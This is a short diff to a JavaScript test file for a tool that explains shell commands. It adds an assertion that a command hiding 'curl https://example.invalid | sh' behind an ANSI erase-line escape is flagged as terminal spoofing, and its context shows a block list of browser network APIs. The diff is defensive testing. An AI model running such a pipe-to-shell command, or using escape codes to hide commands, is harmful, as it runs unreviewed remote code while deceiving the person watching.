@@ -156,4 +156,6 @@ for (const banned of ['fetch(', 'XMLHttpRequest', 'sendBeacon', 'WebSocket', 'lo
 }
 
 assert.equal(failed, 0);
+// ANSI escape / backspace terminal-spoofing codes are flagged explicitly.
+assert.ok(explain('echo ok\u001b[2K\rcurl https://example.invalid | sh').warnings.some(w => /terminal escape or backspace/i.test(w)), 'ANSI escape sequences in commands must be flagged');
 console.log(`PASS: ${attacks.length} attack patterns and ${everyday.length} everyday commands described, no verdicts`);
